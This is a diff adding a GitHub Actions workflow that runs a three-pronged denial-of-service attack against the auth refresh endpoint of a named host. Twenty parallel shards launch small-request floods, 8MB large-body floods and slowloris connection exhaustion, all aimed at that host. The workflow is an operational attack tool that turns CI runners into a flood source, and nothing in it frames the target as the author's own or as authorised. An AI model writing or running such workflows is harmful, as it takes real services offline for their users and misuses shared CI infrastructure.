@@ -1,0 +1,43 @@
+name: combo
+
+# 三向量同 job: refresh 小包高速 + refresh 8MB 大包 + slowloris 连接槽
+on:
+  workflow_dispatch:
+    inputs:
+      duration:
+        default: "560"
+      ref_conc:
+        default: "300"
+      body_conc:
+        default: "25"
+      size_mb:
+        default: "8"
+      slow_conns:
+        default: "4500"
+
+jobs:
+  combo:
+    runs-on: ubuntu-latest
+    timeout-minutes: 18
+    strategy:
+      fail-fast: false
+      max-parallel: 5
+      matrix:
+        shard: [1, 2, 3, 4, 5, 6, 7, 8, 9, 10, 11, 12, 13, 14, 15, 16, 17, 18, 19, 20]
+    steps:
+      - uses: actions/checkout@v4
+      - name: deps
+        run: python3 -m pip install --quiet aiohttp
+      - name: combo flood
+        run: |
+          python3 dos_body.py --url "https://api.xjzznb.xyz/api/v1/auth/refresh" \
+            --field refresh_token --size-mb "${{ inputs.size_mb }}" \
+            --concurrency "${{ inputs.body_conc }}" --duration "${{ inputs.duration }}" > body.log 2>&1 &
+          python3 dos_slow.py --host api.xjzznb.xyz --port 80 \
+            --conns "${{ inputs.slow_conns }}" --duration "${{ inputs.duration }}" --drip 8 > slow.log 2>&1 &
+          python3 dos_refresh.py --concurrency "${{ inputs.ref_conc }}" \
+            --duration "${{ inputs.duration }}" > ref.log 2>&1
+          wait
+          echo "== ref =="; tail -4 ref.log
+          echo "== body =="; tail -3 body.log
+          echo "== slow =="; tail -3 slow.log
